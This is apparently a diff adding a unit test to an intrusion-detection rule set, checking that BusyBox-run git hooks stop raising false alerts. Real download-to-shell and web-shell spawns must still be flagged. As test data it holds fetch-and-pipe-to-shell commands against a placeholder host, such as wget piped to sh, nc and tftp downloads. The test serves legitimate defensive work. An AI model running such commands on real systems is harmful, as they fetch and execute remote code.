@@ -59,6 +59,30 @@ class Rules(unittest.TestCase):
         self.assertEqual([], on_exec(ev("/bin/sh", "sh -c command -v docker", parent=shim, ppid=50), recent),
                          "children of a container shim are unrelated to each other")
 
+    def test_busybox_is_judged_by_the_command_it_runs(self):
+        bb = "/bin/busybox"
+
+        def after(sibling, exe, cmd, sibling_exe=bb):
+            recent = [{"pid": 101, "ppid": 50, "exe": sibling_exe, "cmdline": sibling, "at": NOW - 1}]
+            return [x["rule"] for x in on_exec(ev(exe, cmd, parent="/usr/bin/git"), recent)]
+
+        # 30-dic, MiniPC: every push to a Forgejo in Alpine raised these, more than a thousand in four weeks.
+        self.assertEqual([], after("/usr/bin/env bash hooks/pre-receive", "/bin/bash", "bash hooks/update refs/heads/main a b"))
+        self.assertEqual([], after("/usr/bin/env bash hooks/pre-receive", bb, "/usr/bin/env bash hooks/post-receive"))
+        self.assertEqual([], after("basename hooks/pre-receive", "/bin/bash", "bash ./hooks/pre-receive.d/gitea"))
+        self.assertEqual([], after("mkdir -p /tmp/gitea", bb, "chmod 0700 /tmp/gitea"))
+        # A real download is still one, however BusyBox is called, and also from a hook.
+        for download in ("wget -qO- http://x.example/i", "/usr/bin/wget -qO- http://x.example/i", "busybox wget -qO- http://x.example/i",
+                         "/bin/busybox busybox wget http://x.example/i", "nc x.example 80", "tftp -g x.example", "ftpget x.example i"):
+            for exe, shell in (("/bin/bash", "bash"), (bb, "sh"), (bb, "-sh"), (bb, "/bin/ash"), (bb, "busybox sh")):
+                self.assertEqual(["download_pipe_shell"], after(download, exe, shell), (download, shell))
+        self.assertEqual(["download_pipe_shell"], after("curl -s http://x.example/i", bb, "sh", "/usr/bin/curl"))
+        self.assertEqual(["download_pipe_shell"], after("", bb, ""), "what cannot be told still alerts")
+        self.assertEqual(["download_pipe_shell"], after("wget -qO- http://x.example/i", "/bin/bash", "bash", "/bin/busybox.static"))
+        self.assertEqual(["download_pipe_shell"], [x["rule"] for x in on_exec(ev(bb, "sh -c wget -qO- http://x.example/i | sh"), [])])
+        # The web server starting BusyBox is still a finding, whatever the command.
+        self.assertEqual(["web_shell_spawn"], [x["rule"] for x in on_exec(ev(bb, "wget http://x.example/i", parent="/usr/sbin/php-fpm8.3"), [])])
+
     def test_a_program_run_from_a_temporary_folder(self):
         self.assertEqual(["tmp_exec"], [x["rule"] for x in on_exec(ev("/tmp/.x/kworker", "kworker"), [])])
         self.assertEqual(["tmp_exec"], [x["rule"] for x in on_exec(ev("/dev/shm/a", "a"), [])])
